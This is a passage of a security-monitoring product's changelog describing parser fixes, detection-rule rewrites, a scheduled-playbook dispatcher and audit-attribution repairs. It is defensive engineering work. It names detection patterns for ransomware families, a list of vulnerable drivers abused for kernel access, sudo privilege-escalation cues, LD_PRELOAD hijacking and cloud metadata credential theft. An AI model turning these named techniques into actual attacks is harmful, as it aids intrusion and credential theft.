+family; a `not_regex` carries the exclusion.
+
+That reverses reasoning from the previous release, which left family names
+unconditional on the grounds that "nothing writes Ryuk for any other reason".
+A feed does.
+
+**Gates:** efficacy 636/636 (floor 636) · false positives 0.00% · multiplicity
+mean 1.44 / 588 detected · every shipped rule reachable · no rule fires on the
+state it protects · security regression 3,092 · repo-integrity 14 · tsc clean.
+
+## [2.1090.0] - 2026-08-22
+
+### Fixed — four of these put a value in the user column that no record named
+
+- **SAP invented a user from prose.** The separator class was `[=:\s]+`, so a bare space counted and any English sentence containing the word "user" handed over its next word. SM20's own wording — "User master record for user JRIVERA changed: role SAP_ALL assigned" — produced `user=master`. The grant itself was absent from the message and the record filed at `info`; SAP_ALL is total authorization.
+- **Two divergent copies of the same stop-list.** Two places harvest a space-separated principal — the generic syslog parser and parseLogLine's post-parse enrichment — and each had grown its own list of prose words to refuse, so a word stopped in one still arrived through the other. "RFC call succeeded for the user directory service" wrote `directory` into the user column of a record that names no principal. One list now, in `common.ts`, used by both. This is the same divergent-copy failure the release-notes banner patterns hit.
+- **The shared extractors did not treat `|` as a delimiter**, and a great many products are pipe-delimited with no surrounding spaces. A username swallowed the rest of the segment — `ACME\jrivera|action=Blocked|object=…` in the user column, a name that joins to nothing anywhere and gives the column unbounded cardinality.
+- **…and the verdict half is sharper.** With no `|` terminator the capture could not end at the pipe, so it skipped the real `action=Blocked` and matched the LATER `result=Success` key instead: a blocked event reporting its outcome as a success.
+- **Ivanti Connect Secure's message-id guard asked for eight digits.** ICS writes five — AUT24326, ADM22668 — so no real record ever matched that alternative, in either the parser's guard or the dispatch pre-filter's own copy of it. A primary authentication failure fell to generic syslog with no user, no verdict and no level. Its positional principal also carries an optional realm prefix, `Root::jrivera(Users)[]`, whose `::` is not in the name class, so the realm-qualified shape left the account empty again.
+- **Meraki's pre-filter never learned the model-number hostname.** The parser's guard had been widened to accept `MX84-BRANCH` and the pre-filter had not, so the parser was never called — and the comment sitting directly above that pre-filter predicts exactly this: *"Keep the two in step, or a fix to the parser is dead code."* An ETERNALBLUE IDS alert at Meraki priority 1 arrived as generic key-value text at `info` with neither endpoint.
+
+### Gates
+
+- parser-universe block **3cf**, seventeen assertions. Each fix fails on revert and none crashes. The block pins what the changes must not cost: SAP's explicit `user=` key still wins, a genuine "for user alice" is still harvested, the space-delimited and JSON extractor forms are untouched, and Meraki's lowercase hyphenated hostname still routes.
+- Ledger: **188 fixed, 2 open**.
+
+## [2.1089.0] - 2026-08-22
+
+The front door was counting a product that no longer exists.
+
+`README.md`'s headline is the first factual claim anyone reads, and every number
+in it moves when detection content is added or retired. Nothing checked them, so
+they drifted — all in the flattering direction:
+
+| claim | README said | source has |
+|---|---|---|
+| Log Parsers | 3,903 | **3,879** |
+| Detection Rules | 1,802+ | **1,583** |
+| Cloud Rules | 50+ | **49** |
+| SOAR Playbooks | 400+ | **52** |
+
+The SOAR figure was overstated roughly **sevenfold**. Counting the builder's ten
+starter templates as well still only reaches 62.
+
+None of this was invented. Five releases of duplicate-rule retirement and
+ordinary content churn moved the real numbers while the README kept its own —
+the same way the rule-verification baseline went stale for the same reason, and
+for the same lack of anything recomputing it. `tools/release-notes.mjs` has
+always rewritten the version and inserted the release banner on every cut, so the
+*version* was never wrong; the claims beside it were never touched by anything.
+
+Detection Rules is now stated as what actually ships and is checkable:
+**1,492 correlation + 49 cloud + 42 agent = 1,583**.
+
+### Counted from source, on every run
+
+`tests/readme-claims-match-source.test.ts` recomputes all four from the same
+modules the seeders use — `OUT_OF_BOX_RULES`, `ALL_CLOUD_RULES`,
+`OUT_OF_BOX_AGENT_RULES`, `OUT_OF_BOX_PLAYBOOKS` — plus the distinct
+`parserUsed:` identities across the parser sources, exactly as
+`parser-universe` counts them. No database, so it runs in CI's `security-gate`
+alongside the other source-truth gates.
+
+It checks the headline **and** the three places the body repeats a count, since a
+corrected headline over a stale body is still a wrong README, and it pins the
+version line to `VERSION`.
+
+**Exact numbers, not floors.** `400+` survived being seven times too high
+precisely because a floor reads as true no matter how far the real number falls —
+and a floor cannot catch the direction this actually drifted, which was
+retirement. So the gate rejects any headline count written as `N+`: the README is
+now edited whenever the library is, which is the whole point.
+
+Restoring the shipped claims fails it with all five, naming each.
+
+### It caught a drift on the way in
+
+Merging the rule release that landed during this work moved the correlation
+library again, and the gate failed on the merge — headline **1,592**, source
+**1,583** — before anything was cut. Nine more rules had been retired. That is
+the intended behaviour and the reason for exact counts: the README is now edited
+in step with the library rather than years after it.
+
+The rule-verification baseline had drifted the same way in the same merge (1,551
+claimed, 1,541 defined). Regenerated after the usual arithmetic check — the
+library shrank by 28 while PROVEN fell 11 and UNTESTED fell 17, summing to
+exactly 28, so every lost proof left with a rule. Baseline now **1,523 rules ·
+467 PROVEN · 1,054 UNTESTED · 0 DEAD · 0 NOISY · 2 POLICY**; `rules:verify` 7/7.
+
+### Gates
+
+- **`readme-claims-match-source`, 15 assertions**, in CI's `security-gate`.
+- `security-regression` **3,093 / 3,093** · `soar-scheduler` **37 / 37** ·
+  `audit-attribution-durability` **21 / 21** · `pipeline-field-extraction`
+  **33 / 33** · `rule-ledger-baseline-freshness` **7 / 7** · `repo-integrity`
+  **14 / 14** · `tsc` clean.
+
+## [2.1088.0] - 2026-08-22
+
+### Nine more critical rules nothing had ever reached
+Hive ransomware targeting Veeam, HMI remote access, process hollowing, HSM key extraction, HSM admin sessions, IcedID/BokBot, ICS protocol command injection, and the ransomware mass-rename pair — all rewritten on evidence the products actually emit.
+
+### A five-way deception cluster
+`Honey Credential Used in Authentication`, `Honey User Account Login Attempt`, `Honeypot Credentials Used in Production` and `Honeypot Service Accessed` all said the same thing — **a decoy was touched** — in four different vocabularies. None of them could fire, because each needed its own verdict word.
+
+The survivor crosses every deception noun (*pot, net, token, file, credential, account, user, asset, service*) with every access verb, so a fifth spelling will not need a sixth rule. A honeypot being *deployed* stays quiet.
+
+### Three more duplicates, all invisible to the name audit
+Found by the multiplicity bench once the rewrites made their twins fire:
+
+| Retired | Into |
+|---|---|
+| HMI Remote Access Unauthorized | HMI Remote Access from Unexpected Location |
+| Hive Ransomware Indicators | Ransomware Indicator *(a strict subset — the generic rule already read `hive` next to a ransom word)* |
+| IcedID Banking Trojan C2 Communication | IcedID/BokBot Banking Malware |
+
+Plus `Ransomware Mass File Rename` and `Communication with Known Malware C2 Infrastructure`.
+
+### Two training records were raising criticals
+`\bransomware` fired on **"ransomware awareness module completed by 412 staff"**. This is the same class as the deepfake training line two releases ago: a security-education record names the threat and nothing else happens. The generic token now needs an event word within 60 characters — while the **family** names stay unconditional, because nothing writes "Ryuk" or "LockBit" for any other reason.
+
+`\bHive\b` needs a ransom word within 40 characters, because **Apache Hive is a product** and its query logs would otherwise raise a critical every time one ran.
+
+### Two decoys caught over-broad rules mid-batch
+- **`CKA_EXTRACTABLE` matched a key generated correctly.** The PKCS#11 flags are not symmetrical: `CKA_EXTRACTABLE=false` is the *safe* value and `CKA_SENSITIVE=false` is the weakening, so each needs its own value test. A bare attribute match alerted on good key hygiene.
+- **The Modbus rule now reads WRITE function codes only.** A read poll is the overwhelming majority of plant traffic.
+
+### The gate caught a duplicate decoy id
+`repo-integrity` flagged a duplicate benign-template id: a decoy for the Modbus read poll already existed. Mine was dropped rather than renamed — the corpus had already covered that case, and two templates under one id hide one result behind the other.
+
+### Honest limits
+- **1,071 of 1,551 rules (69%) are still UNTESTED** — 291 critical, 582 high. This is the first release where the untested share has fallen below 70%.
+- **111 name-collision pairs remain, 47 sharing a technique** — from 167 / 103 when the audit was written. Three of the merges this release were pairs the audit *cannot* see, which is why the older, slower instrument still runs.
+
+### Gates
+- Detection efficacy **626/626**, floor ratcheted 612 → 626. 14 new scenarios, 8 new benign decoys.
+- False-positive rate **0.00%** across 434 benign templates.
+- Alert multiplicity **1.43**, worst 4.
+- Security-regression 3,093 invariants. Reachability **100%**. Rule ledger DEAD 0, NOISY 0.
+- Healthy-state and advisory checks, dead-branch, collision, claim-gate, repo-integrity: all clean.
+- UNTESTED 1,088 → **1,071**; shipped rules 1,560 → **1,551**.
+
+## [2.1087.0] - 2026-08-22
+
+Build 57's SOAR audit. The critical finding is real and now verified by watching
+a real scheduled playbook fire on the minute against PostgreSQL 16 — and the
+scheduler that fixes it needed two corrections before it was safe to run, because
+what sits on the other side of this cron is a **response action**, not a report.
+
+### Scheduled playbooks had nothing to dispatch them
+
+`SOAR-001`: a playbook with `triggerType: "scheduled"` stored its cron expression,
+displayed as enabled, and **no code anywhere in the server ever read it.** Daily,
+weekly and monthly automation an operator had configured could never run.
+`server/reportScheduler.ts` had existed for scheduled reports the whole time;
+SOAR simply had no equivalent.
+
+`server/soarScheduler.ts` registers enabled scheduled playbooks on the elected
+leader, reconciles every 60 seconds, and stops on demotion — verified against the
+existing leader lifecycle, so a demoted worker cannot keep dispatching shared
+playbooks alongside the new leader.
+
+Proven live: a contained wait-only playbook on `*/5 * * * *` produced
+
+```
+status completed · trigger_source scheduled · steps_completed 1
+created_at 2026-08-22 00:20:00.016
+```
+
+on the boundary. Before the change, the same playbook produced nothing.
+
+### A syntax check is not a rate limit
+
+The supplied scheduler rejected only node-cron's six-field per-second form. Four
+different five-field spellings of **every minute** pass `cron.validate` — a bare
+star, a step of one, the range `0-59`, and a sixty-entry list — and a schedule
+pinned to a single hour still fires sixty times inside it.
+
+**Cooldown is not a backstop.** `cooldownMinutes` defaults to 5, but the create
+schema accepts `0` and `playbookCooldownActive()` returns false for `0` — so
+`{ schedule: every-minute, cooldownMinutes: 0 }` is reachable and unthrottled:
+sixty containment runs an hour, which is the response storm cooldown exists to
+prevent.
+
+`reportScheduler.ts` learned this for reports and floors them hard — a handful of
+fixed literal minutes — but that rule rejects "every 15 minutes", which is
+legitimate for response automation. So the floor here counts the minute field's
+**actual fires per hour** rather than pattern-matching its spelling: steps,
+ranges and lists are all expanded and measured the same way, and the limit is 12
+per hour (no faster than every five minutes).
+
+| rejected | accepted |
+|---|---|
+| `* * * * *`, a step of one, `0-59`, a 60-entry list, `* 3 * * *` — 60/hour | `*/5` 12/hour · `*/15` 4/hour · `0,30` 2/hour · `0 3 * * *` 1/hour |
+
+### A cron task must obey the settings the playbook has now
+
+Each task closed over the playbook row read at **registration**, and
+reconciliation only re-registers when the expression or timezone changes. So
+switching a containment playbook to approval-required, lengthening its cooldown,
+or deleting it had no effect for as long as the schedule text was untouched — the
+captured row kept firing with its original settings.
+
+The dispatcher takes an id and re-reads the row at fire time now. Measured live,
+mid-schedule, with the cron expression never touched:
+
+```
+00:20:00  requiresApproval false  →  completed          steps_completed 1
+          ── flipped requiresApproval to true, schedule text unchanged ──
+00:25:00  requiresApproval true   →  waiting_approval   steps_completed 0
+```
+
+Under the captured object that second run would have executed its steps. The
+re-read also closes the window between a delete and the next reconcile.
+
+### Two smaller findings, both real
+
+`SOAR-002`: the create schema silently stripped `approvalTimeoutMinutes`,
+`maxConcurrentExecutions` and `estimatedDuration`, so a playbook created with an
+explicit approval timeout or concurrency cap quietly got the database default and
+only a later PATCH could set them. Bounded validation added; verified through the
+real API — a playbook created with timeout 1, concurrency 2 and duration 3
+persisted all three.
+
+`SOAR-003`: a failed or partially-failed run left `error_message` blank because
+the cause lived only inside the `execution_log` JSONB, so the list and detail
+views showed a failed containment with no reason. The first failed step's error
+is copied into the terminal record now, named by step and bounded at 2,000
+characters, and a successful run still leaves it null.
+
+### Gates
+
+- **`soar-scheduler`, 37 assertions**, in CI's `security-gate`. Most of the
+  cadence assertions are executable: every every-minute spelling is rejected and
+  every real cadence accepted, with the fires-per-hour printed. It also pins the
+  leader lifecycle, the fire-time re-read, and the two smaller fixes. Against
+  the shipped code it cannot even resolve the module.
+- `security-regression` **3,093 / 3,093** · `parser-universe` **742 / 742** ·
+  `audit-attribution-durability` **21 / 21** · `pipeline-field-extraction`
+  **33 / 33** · `rule-ledger-baseline-freshness` **7 / 7** ·
+  `b57-extended-tenant-ioc` **28 / 28** · `tenant-workspace-predicate`
+  **17 / 17** · `b57-remediation` **48 / 48** · `control-plane-freshness`
+  **37 / 37** · `repo-integrity` **14 / 14** · `npm test`, `tsc`,
+  `npm run build` clean.
+
+### And the freshness gate from 2.1082.0 earned its place on the way in
+
+Merging the two rule releases that landed during this work made
+`rule-ledger-baseline-freshness` fail immediately: the checked-in baseline
+claimed **1,560** rules while the source library defines **1,550**. Ten rules had
+been retired without regenerating it — the same drift that had gone unnoticed for
+five releases, caught this time in a database-free check before the release was
+cut rather than by an external audit.
+
+Regenerated against a fresh PostgreSQL 16 after the same arithmetic check: the
+library shrank by 28 and PROVEN fell 11 while UNTESTED fell 17, which sums to
+exactly 28 — every lost proof left with a rule, nothing still shipping lost its
+proof. Baseline now **1,532 rules · 459 PROVEN · 1,071 UNTESTED (69.9%) · 0 DEAD
+· 0 NOISY · 2 POLICY**, and `rules:verify` is 7/7 against it.
+
+### The audit's own notes, unchanged
+
+Manual runs stay exempt from cooldown by design — cooldown is an anti-storm
+control on the automatic paths, and an analyst re-running a response after
+investigation is deliberate. Approval expiry remains sweep-based on a five-minute
+leader cadence, so a timed-out approval can stay visible for up to that long.
+The audit did not exercise a multi-worker demotion; the stop path is wired into
+the same singleton list every other leader-only engine uses.
+
+## [2.1086.0] - 2026-08-22
+
+### A new defect class: rules that read the advice, not the event
+A cloud posture finding raised **four** alerts:
+
+```
+Cloud posture: EC2 instance i-0a1b2c3d4e5f has IMDSv1 ENABLED (metadata reachable
+without a session token) — an SSRF could steal the 'app-prod-role' role
+credentials. Set HttpTokens=required (IMDSv2-only).
+```
+
+The posture rule that owns it — correct. Plus a **Windows** token-theft rule, an **Azure** managed-identity rule firing on an **AWS** instance, and a generic IMDS abuse rule. Three of the four were matching the sentence that *explains* the risk.
+
+A posture finding is not a healthy state; the weakness is really there, so it does not belong in the healthy-state corpus. It is its own class: **a real finding, reported by naming the attack it enables.** `tools/rule-healthy-state-audit.mjs` now carries a second corpus for it, gated deliberately weakly at **one alert per line** — an advisory describes one weakness and legitimately has one owner. The gate cannot tell whether the rule that fired is the *right* one, only that the others have stopped.
+
+### What the new gate found on its first run
+One line — `41 hosts have SMBv1 enabled — a worm such as EternalBlue could spread laterally. Remove the SMB1 feature.` — raised three:
+
+- **`\bWORM\b` in the immutable-backup rule matched "a WORM such as EternalBlue".** WORM there means write-once storage; case-insensitively it is also the malware sense, and nothing separated them. Fixing that exposed a second defect the decoy caught: **`WORM retention ENABLED` is the hardened state**, and the rule was alerting on it as a deletion attempt.
+- **`Windows Kernel Exploit Attempt` carried EternalBlue and MS17-010** — a remote SMB exploit, not a local kernel privilege escalation. Its description's claim about "EternalBlue derivatives" was doing the work its pattern could not.
+- **`EternalBlue MS17-010 Exploitation` fired on the bare family name in advice.** It now needs an event word within 60 characters, so a sighting fires it and a sentence about worms does not.
+
+### Two duplicates the name audit is blind to
+The collision audit's fourth tier retired eleven pairs. Then the multiplicity bench found two more that the **name** audit cannot see by construction:
+
+- `Linux LD_PRELOAD Hijacking` vs `Linux LD_PRELOAD Injection` — two of three meaningful words shared, different technique ids, so the pair scored below the reporting threshold.
+- `Container Process Execution via exec` vs `Kubernetes Pod Exec into Running Container` — almost no words in common.
+
+Both became visible the moment the merges above made their twins fire. This is the audit's stated blind spot, demonstrated — and the reason the older, slower instrument is still worth running.
+
+In each case the survivor is the **other** rule: it holds the correct ATT&CK id (T1574.006 for LD_PRELOAD, T1609 for container exec) and, for the Kubernetes pair, already read the audit-log JSON forms — `requestURI`, `resource`/`subresource` — that the twin did not.
+
+### Eleven duplicates from the fourth tier
+`Reflective DLL Injection`, `Container Process Execution Anomaly`, `LD_PRELOAD Hijacking Detected`, `Kernel Driver Exploitation`, `GDPR Data Subject Request Data Over-Access`, `Living-Off-the-Land Binary (LOLBin) Abuse Chain`, `Email Attachment Malware Detected`, `Container Escape Attempt Detected`, `Large File Upload to Personal Storage`, plus the multi-cloud IMDS duplicate.
+
+Six survivors were rewritten rather than unioned. The LD_PRELOAD rule deliberately does **not** read a bare `LD_PRELOAD=*.so` — jemalloc, faketime and audit shims are set that way by ordinary unit files every boot, and alerting on them would bury the real case. Sudo abuse is visible in the command line (`sudo -l`, a `NOPASSWD ALL` entry, a GTFOBins shell), not in a log saying "privesc". The BYOVD union is the driver list itself: gdrv, dbutil_2_3, mhyprot, RTCore64, WinRing0, iqvw64e, Truesight, viragt64, aswArPot.
+
+### A name that was narrower than its rule
+`AWS EC2 Instance Metadata Service Abuse` → **`Cloud Instance Metadata Service (IMDS) Abuse`**. It keys on `169.254.169.254`, which is the metadata address on AWS, Azure *and* GCP — so the old name told a responder it covered one cloud when it covers three.
+
+### Honest limits
+- **1,088 of 1,560 rules (70%) are still UNTESTED** — 307 critical, 583 high.
+- **114 name-collision pairs remain, 50 sharing a technique** — from 167 / 103 when the audit was written. The advisory corpus holds five lines and will only grow when a new instance turns up; like the healthy-state corpus it is *written, not captured*, and a rule that passes can still read prose these five do not cover.
+
+### Gates
+- Detection efficacy **612/612**. False-positive rate **0.00%**. Alert multiplicity **1.43**, worst 4.
+- Security-regression 3,093 invariants. Reachability **100%**. Rule ledger DEAD 0, NOISY 0.
+- Healthy-state clean, **including the new advisory check**. Dead-branch, collision, claim-gate, repo-integrity: all clean.
+- Shipped rules 1,572 → **1,560**.
+
+## [2.1085.0] - 2026-08-22
+
+### Fixed
+
+- **ESET reported `threat=none` on a Trojan.** The capture required `threat` to be followed immediately by `=` or `:`, and ESET writes `threat_name=` — the underscore made it miss. The message then asserted there was no threat, which is a claim rather than an absence, and `level` reads the same variable so the detection also filed at `info`. `object_uri` was missed the same way, leaving an empty `object=`.
+- **ESET defaulted to `allow`.** `isBlock ? "deny" : "allow"` meant a line whose action was unreadable stated that the malware had been permitted to run. A product that says nothing about containment now has this parser say nothing either.
+- **The LEEF message was the vendor and the event id.** LEEF names the event in `name=` and describes it in `desc=`; the fallback used neither, so a Deep Security IPS block of an Apache Struts OGNL injection read as "Trend Micro 4000000". `msg=` still wins when present.
+- **vCenter's audit trail was the raw line.** vpxd writes `Event [id] [seq] [time] [vim.event.Type] [severity] [principal] [object] [chain] [description]`, and none of it was read: `user` stayed empty unless the line happened to match the "User x@ip logged in" shape. A PermissionAdded event granting the Administrator role to a service account arrived at `info` with no actor — on the control plane for every virtual machine in the estate.
+- **A Kafka authorization decision had no verdict.** `kafka.authorizer.logger` writes one fixed sentence, and there is no `src=`, no `user=` and no `msg=` in it for the generic extractors to find. A denied read of a cardholder topic arrived at `info` with no action and no source address. Kafka prefixes a principal with its type; the prefix is now its own field rather than glued to the account name, where it would never have joined to the same user from any other source.
+
+### Not shipped
+
+- A LEEF `sev` banding was written and then **measured**: `normalizeLevel` already maps the numeric 1-10 scale correctly (8→error, 2→info), so the change was redundant and would have silently reclassified `sev=7` from warn to error on no evidence. It was removed rather than kept and credited. The gate keeps its assertions, which pin behaviour nothing else pinned.
+
+### Gates
+
+- parser-universe block **3ce**, seventeen assertions. Each shipped fix fails on revert and none crashes. The block pins what the changes must not cost: an ESET line with no readable action still does not report "allow", `msg=` still wins in LEEF, an ordinary `VmPoweredOnEvent` is still `info`, `sev=2` is still not an alert, and an ALLOWED Kafka read is still not a denial.
+- Ledger: **182 fixed, 2 open**.
+
+## [2.1084.0] - 2026-08-21
+
+Build 57's adversarial authorization and auditability audit. Both findings are
+real, and both were verified against a live server and PostgreSQL 16 — the
+revocation performed through the authenticated route, the audit rows read back
+out of the database.
+
+### The audit table could not say who did it
+
+`AUDIT-001`: the durable dual-write took the indexed `user_id` and `tenant_id`
+columns from `req.user` alone. Handlers that derive the caller server-side and
+pass it inside `details` **without** the Request wrote rows with a populated JSON
+blob and blank indexed columns — and audit filtering, investigation and
+compliance reporting all key on those columns. "Who changed this log source" was
+unanswerable without reading JSON.
+
+The manifest presents this as a legacy-call-site problem. It is **31 call sites**:
+log sources, alerts, correlation rules, compliance reports, integrations, SLA
+configs, AI task assignments and Sigma rules — every one a configuration or
+alert mutation an auditor would expect to attribute.
+
+`resource_id` had the matching defect. It fell back to `details.userId` before
+`sourceId`, `agentId`, `ruleId` or `iocId`, so a source-creation row pointed its
+resource at the **actor** instead of the source that changed.
+
+Proven live on one of those request-less sites — creating a log source through
+`POST /api/siem/log-sources`:
+
+```
+event_type   config_change          action        log_source_created
+user_id      aaaaaaaa-…-444444444444   (was blank)
+tenant_id    default                   (was blank)
+resource_id  0767def8-…-6af9ca165cc8   the SOURCE, not the actor
+```
+
+### Revoking a machine credential left no record
+
+`AUDIT-002`: `POST /api/agents/:id/revoke` invalidated an agent's credential and
+wrote no durable audit event at all — a credential lifecycle action with no
+queryable evidence. It emits one now, after the tenant check, so a refused
+revoke cannot write a success record.
+
+Proven live end to end: revoke returned 200, the former key's next heartbeat
+returned **401 "Agent access revoked or suspended"**, and the event store held
+
+```
+event_type agent_revoked · user_id <the admin> · tenant_id default
+resource_type agent · resource_id <the revoked agent> · outcome success
+description "Agent credential revoked: Adversarial Audit Agent"
+```
+
+The event type is a named `SecurityEvents.AGENT_REVOKED` constant rather than the
+bare string the patch used: the durable-audit allowlist is keyed on that exact
+value, so a call-site typo would have made the event silently non-durable — the
+very failure being fixed.
+
+The audit's authorization checks reproduced as reported: `GET /api/agents`,
+`GET /api/security-audit-logs`, `POST /api/response/block-ip` and
+`POST /api/backups/secure/create` all return **401** unauthenticated.
+
+### The fallback is only safe while `details.userId` means the actor
+
+This is the part worth stating plainly, because the fix reads an actor identity
+out of a caller-supplied object and writes it into the one column that exists to
+say who did something.
+
+It is safe **today**: at all 31 request-less sites `userId` is a bare
+`{ userId, … }` shorthand for a local the handler derived from the session
+(`req.user?.claims?.sub || req.user?.id`), and the only two explicit assignments
+are the OIDC login paths, where the subject *is* the actor and — on a failure —
+is the only identity there is. The request-derived value still wins wherever a
+Request is passed.
+
+It would stop being safe the moment a handler wrote
+`auditLog(EVENT, { userId: req.params.id })` with no request: that records the
+**target** of an action as the actor who performed it, a forged attribution in
+the audit table. `tests/audit-attribution-durability.test.ts` scans every
+`auditLog` call in `server/` and fails on exactly that shape — verified by
+introducing it and watching the gate name the file and line.
+
+### Gates
+
+- **`audit-attribution-durability`, 21 assertions**, in CI's `security-gate`.
+  Reverting the two fixes fails 18 of them; introducing a target-as-actor call
+  site fails the scan by name.
+- `security-regression` **3,093 / 3,093** · `parser-universe` **725 / 725** ·
+  `pipeline-field-extraction` **33 / 33** · `rule-ledger-baseline-freshness`
+  **7 / 7** · `b57-extended-tenant-ioc` **28 / 28** ·
+  `tenant-workspace-predicate` **17 / 17** · `b57-remediation` **48 / 48** ·
+  `control-plane-freshness` **37 / 37** · `repo-integrity` **14 / 14** ·
+  `npm test`, `tsc`, `npm run build` clean.
+
+### Noted, not fixed
+
+`resource_type` stays null on those 31 sites — they pass a resource *id* but no
+type, and it is not inferable from the call. The rows are attributable and point
+at the right object; typing them is a separate pass across 31 handlers.
+
+The audit's own note stands: the log-source tenant-list finding it saw is the one
+already fixed in 2.1081.0, against a newer baseline than the archive it tested.
+
+## [2.1083.0] - 2026-08-21
+
+Build 57's pipeline, field-extraction and agent audit. Both findings are real,
+and this is the first release verified by **running the product** — a live server
+against PostgreSQL 16, events pushed through the real HTTP routes, columns read
+back from the database.
+
+### A producer that spelled its fields the obvious way lost half of them
+
+`PIPE-001`: a webhook event carrying camelCase `destinationIp` stored the value
+only in `raw_payload`. `security_logs.destination_ip` stayed empty and
+`destinationIp:` in ExQL returned nothing — while `sourceIp:` on the same event
+worked. Snake-case input happened to work, so the behaviour depended on which
+spelling the producer chose.
+
+Measured, same event, same route, same server:
+
+| | `source_ip` | `destination_ip` | `port` |
+|---|---|---|---|
+| shipped 2.1082.0 | 198.51.100.10 | **(empty)** | **(empty)** |
+| with the fix | 198.51.100.10 | 203.0.113.80 | 8443 |
+
+**The cause is one line, not two call sites.** `pick()` in the normalizer is
+case-sensitive — `getNestedValue` does a plain `obj[path]` — so every spelling
+must be listed literally, and the two lists had drifted apart:
+
+```
+source      : src, src_ip, srcip, source_ip, sourceIp, host.ip, c-ip, remote_addr
+destination : dst, dst_ip, dstip, destination_ip, dest_ip
+```
+
+The source list carries the camelCase spelling. The destination list never did,
+and neither port list did either. The audit found the symptom and repaired the
+two webhook mappers; `server/logNormalizer.ts` is shared by **syslog, OTLP, HEC,
+the agent path and both webhook paths**, so repairing two call sites left every
+other path losing the same field. The list is fixed now — which is also why
+`port` recovers above, a field the supplied patch does not touch at all. The
+mapper-level fallbacks are kept as defence in depth.
+
+### An agent could report fields nothing downstream could search
+
+`AGENT-001`: `POST /api/agents/logs` accepted destination, user, action,
+protocol, port and process metadata, then forwarded only `sourceIp` and raw
+metadata into the shared writer. An analyst could search the message marker and
+nothing else — on the transport uniquely able to report process detail.
+
+`IngestableLog` carries transport-normalized fields now, the agent mapper maps
+them and builds an ECS tree from its metadata, and the shared writer prefers the
+**parser's** value with the transport's as fallback — the parser read the actual
+message, the transport only declared a field. The ECS trees merge with the
+parser's winning on conflict.
+
+Verified live, one agent event through the real bearer-authenticated route:
+
+```
+source_ip 198.51.100.20   destination_ip 203.0.113.251   port 443
+protocol https   user agent.audit.user   action process_start
+source_agent_type agent   source_agent_id 99999999-…
+normalized_payload->process->name  agent-audit-proc
+```
+
+### How this was verified
+
+PostgreSQL 16, schema pushed with `drizzle-kit`, a tenant seeded, `npm run build`
+and the production server started — then a log source created with a hashed
+webhook token and an agent enrolled with a hashed API key, and events pushed
+through `POST /api/siem/log-sources/:id/webhook` and `POST /api/agents/logs`.
+The before/after table above is two runs of the same event against the same
+server, rebuilt in between: **the shipped build genuinely loses those columns.**
+
+### Gates
+
+- **`pipeline-field-extraction`, 33 assertions**, in CI's `security-gate`. Most
+  are behavioural: seven source/destination spelling pairs and five port
+  spellings through `normalizeLog`, asserted at both ends — testing one end is
+  how the asymmetry survived. Against the shipped code it fails 22 of 33.
+- One security-regression invariant needed its accepted **shape** widened, not
+  its requirement: it counted the literal `normalizedPayload: gate.normalizedPayload`
+  and the merge form replaced one of the two. It now matches either spelling and
+  still requires the gate's tree inside each — checked by deleting one and
+  watching it fail.
+- `security-regression` **3,093 / 3,093** · `parser-universe` **725 / 725** ·
+  `rule-ledger-baseline-freshness` **7 / 7** · `b57-extended-tenant-ioc`
+  **28 / 28** · `tenant-workspace-predicate` **17 / 17** · `b57-remediation`
+  **48 / 48** · `control-plane-freshness` **37 / 37** · `repo-integrity`
+  **14 / 14** · `npm test`, `tsc`, `npm run build` clean.
+
+### The audit's own limits, unchanged
+
+Arbitrary vendor JSON stays in `raw_payload` and is deliberately not promoted to
+a first-class searchable field — that needs an explicit mapping or a governed
+field definition, and the audit's recommendation against unbounded schema growth
+stands. No OS-specific endpoint installer was executed; this is the server-side
+enrollment and delivery contract. A live AI model is still unconfigured, so AI
+Log Search continues to disclose its keyword/ExQL fallback. The two-tenant
+agent-key negative test was not repeated.
+
+## [2.1082.0] - 2026-08-21
+
+Build 57's rule-engine audit. Its one code change is here — and running the gate
+it repairs, against a real PostgreSQL 16, found that the gate had been failing on
+main for a reason nobody could see.
+
+### The reported cause does not reproduce
+
+`RULE-001` says the ledger child process "did not load `.env`, so
+`npm run rules:verify` failed when `DATABASE_URL` was defined only in `.env`",
+and repairs it by passing `--env-file-if-exists=.env` to the child.
+
+A child process inherits `process.env`. Measured directly — a parent launched
+exactly as the package script launches it, spawning the child exactly as the
+harness spawns it:
+
+```
+PARENT sees DATABASE_URL = postgresql://from-dotenv/db
+CHILD  sees DATABASE_URL = postgresql://from-dotenv/db
+```
+
+The flag is kept, because keeping the child's environment resolution identical
+to the package script that launches the parent is worth having on its own. It is
+not what restores `DATABASE_URL`.
+
+### What actually happens is that the gate cannot say why it failed
+
+The harness spawned the ledger with `stdio: "ignore"`. Every failure — an
+unreachable database, an unseeded one, a throw inside the tool — produced
+exactly one line, and no other information at all:
+
+```
+❌ the ledger tool failed to run: Command failed: npx tsx …/rule-verification-ledger.mjs
+```
+
+That is the whole diagnostic. An investigator has nothing to go on but the
+command, which is why this audit reached a mechanism that does not exist. It is
+the same shape as the `npm ci` blocker in 2.1077.0, where npm reported a missing
+lockfile about a lockfile that was present: **the misleading error cost more than
+the defect.**
+
+The child's streams are captured and printed now. The same failure, today:
+
+```
+crash: Error: rules did not load — is the DB seeded?
+    at buildLedger (tools/rule-verification-ledger.mjs:112:52)
+…
+[Seed] No tenants found — rules will be seeded when first tenant is created
+```
+
+Which names the real precondition in one line: **the database needs a tenant
+before rules seed at all.** Nothing had ever said so.
+
+### And then the gate ran, and it was red
+
+With a real PostgreSQL 16, a pushed schema and a tenant, `npm run rules:verify`
+reported **6 passed, 1 failed**:
+
+> ✗ PROVEN fell from 472 to 461. A rule that used to be demonstrated on a real
+> attack line no longer is — that is a regression even though nothing looks
+> broken.
+
+The checked-in baseline claimed **1,572 rules / 472 PROVEN / 1,098 UNTESTED**.
+The tool measured **1,544 / 461 / 1,081**. Not an artifact of this environment:
+the same numbers came back from a second, independently created database, at
+2.1079.0 — *the commit that last wrote the baseline*. The audit's reported
+figures ("1,572 rules; 472 proven; 7 assertions passed") are the baseline's, not
+a measurement.
+
+The source library defines 1,513 out-of-box rules plus 49 cloud rules = **1,562**,
+and the database held exactly 1,562 (1,544 enabled). Nothing was under-seeded.
+The baseline was simply stale: five releases of duplicate-collision work retired
+51 rules, and none regenerated it.
+
+The arithmetic settles what kind of drop it was:
+
+| | baseline | live | delta |
+|---|---|---|---|
+| rules | 1,572 | 1,544 | **−28** |
+| PROVEN | 472 | 461 | −11 |
+| UNTESTED | 1,098 | 1,081 | −17 |
+
+−11 and −17 sum to exactly the −28 rules that left. **Every lost proof left with
+a rule; nothing still shipping lost its proof.**
+
